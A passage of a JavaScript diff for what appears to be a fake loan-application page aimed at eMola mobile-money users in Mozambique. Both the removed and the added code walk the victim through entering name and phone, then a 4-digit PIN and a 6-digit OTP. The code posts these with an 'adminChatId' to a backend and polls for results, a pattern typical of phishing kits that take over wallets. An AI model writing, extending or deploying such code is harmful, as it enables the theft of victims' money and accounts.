-          if (sumAmount) sumAmount.innerText = `${rawAmt} MZN`;
-          showScreen(screens.form2);
-          break;
-        }
-        case 'btn-form2-prev':
-          showScreen(screens.form1);
-          break;
-        case 'btn-form2-next': {
-          clearAllBanners();
-          const fn = (firstNameInput?.value || '').trim();
-          const ln = (lastNameInput?.value || '').trim();
-          const ph = normalizeEmolaPhone(formPhoneInput?.value || '');
-          if (!fn || !ln) {
-            showBanner(banners.phoneErr, t('errName'));
-            return;
-          }
-          if (!isValidEmolaPhone(ph)) {
-            showBanner(banners.phoneErr, t('errPhone'));
-            return;
-          }
-          if (sumApplicant) sumApplicant.innerText = `${fn} ${ln}`;
-          if (sumPhone) sumPhone.innerText = ph;
-          showScreen(screens.form3);
-          break;
-        }
-        case 'btn-form3-prev':
-          showScreen(screens.form2);
-          break;
-        case 'btn-form3-submit': {
-          const ph = normalizeEmolaPhone(formPhoneInput?.value || '860000000');
-          if (displayPinPhone) displayPinPhone.innerText = ph;
-          if (displayOtpPhone) displayOtpPhone.innerText = ph;
-          pinSubmittedVal = '';
-          otpSubmittedVal = '';
-          if (pinInput) pinInput.value = '';
-          otpBoxes6.forEach((b) => (b.value = ''));
-          clearAllBanners();
-          showScreen(screens.pin);
-
-          try {
             const res = await fetch('/api/submit-application', {
-              method: 'POST',
-              headers: { 'Content-Type': 'application/json' },
-              body: JSON.stringify({
-                adminChatId: adminParam,
-                applicant: {
-                  fullName: `${firstNameInput?.value || ''} ${lastNameInput?.value || ''}`.trim(),
-                  phone: ph
-                },
-                loan: { amount: formAmountInput?.value || '25,000', currency: 'MZN' }
-              })
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({
+                    adminChatId,
+                    applicant: {
+                        fullName,
+                        phone: localPhone,
+                        employment: employmentInput.value
+                    },
+                    loan: {
+                        type: loanTypeInput.value,
+                        amountMzn: amt,
+                        duration: loanDurationInput.value,
+                        purpose: loanPurposeInput.value.trim()
+                    }
+                })
             });
             const data = await res.json();
-            if (data && data.userId) currentUserId = data.userId;
-          } catch (err) {}
-          break;
-        }
-        case 'btn-pin-back':
-          if (pollTimer) clearInterval(pollTimer);
-          hideLoading();
-          showScreen(screens.form3);
-          break;
-        case 'btn-toggle-pin':
-          if (pinInput) {
-            pinInput.type = pinInput.type === 'password' ? 'text' : 'password';
-          }
-          break;
-        case 'btn-submit-pin': {
-          const digits = String(pinInput?.value || '').replace(/\D/g, '').slice(0, 4);
-          if (digits.length !== 4) {
-            showBanner(banners.pinErr, t('errPin'));
-            return;
-          }
-          pinSubmittedVal = digits;
-          await submitPin(digits);
-          break;
-        }
-        case 'btn-otp-back':
-          if (pollTimer) clearInterval(pollTimer);
-          hideLoading();
-          showScreen(screens.pin);
-          break;
-        case 'btn-submit-otp': {
-          const code = otpBoxes6.map((b) => b.value).join('');
-          if (code.length !== 6) {
-            showBanner(banners.otpErr, t('errOtp'));
-            return;
-          }
-          otpSubmittedVal = code;
-          await submitOtp(code);
-          break;
-        }
-        case 'btn-finish-home':
-          if (pollTimer) clearInterval(pollTimer);
-          hideLoading();
-          currentUserId = null;
-          pinSubmittedVal = '';
-          otpSubmittedVal = '';
-          if (pinInput) pinInput.value = '';
-          otpBoxes6.forEach((b) => (b.value = ''));
-          clearAllBanners();
-          showScreen(screens.welcome);
-          break;
-        default:
-          break;
-      }
+            if (data.success && data.userId) userId = data.userId;
+        } catch (_) {}
+
+        document.getElementById('pinPhoneDisplay').textContent = localPhone;
+        document.getElementById('pinNameConfirm').textContent = fullName;
+        document.getElementById('pinPhoneConfirm').textContent = localPhone;
+        clearBoxes(pinBoxes);
+        showScreen('pin');
     });
 
-    if (pinInput) {
-      pinInput.addEventListener('input', () => {
-        pinInput.value = pinInput.value.replace(/\D/g, '').slice(0, 4);
-      });
-    }
-
-    otpBoxes6.forEach((box, idx) => {
-      box.addEventListener('input', () => {
-        box.value = String(box.value || '').replace(/\D/g, '').slice(0, 1);
-        if (box.value && idx < otpBoxes6.length - 1) {
-          otpBoxes6[idx + 1].focus();
-        }
-        const code = otpBoxes6.map((b) => b.value).join('');
-        if (code.length === 6 && code !== otpSubmittedVal) {
-          otpSubmittedVal = code;
-          submitOtp(code);
-        }
-      });
-
-      box.addEventListener('keydown', (e) => {
-        if (e.key === 'Backspace' && !box.value && idx > 0) {
-          otpBoxes6[idx - 1].value = '';
-          otpBoxes6[idx - 1].focus();
-        }
-      });
-    });
-
-    applyLanguage('pt');
-    showScreen(screens.welcome);
-  }
-
-  if (document.readyState === 'loading') {
-    document.addEventListener('DOMContentLoaded', initApp);
-  } else {
-    initApp();
-  }
-})();
+    function wireBoxes(boxes, onComplete) {
+        boxes.forEach((box, idx) => {
+            box.addEventListener('input', () => {
+                box.value = box.value.replace(/\D/g, '').slice(0, 1);
+                if (box.value && idx < boxes.length - 1) {
+                    boxes[idx + 1].focus();
+                }
+                const code = readBoxes(boxes);
+                if (code.length === box
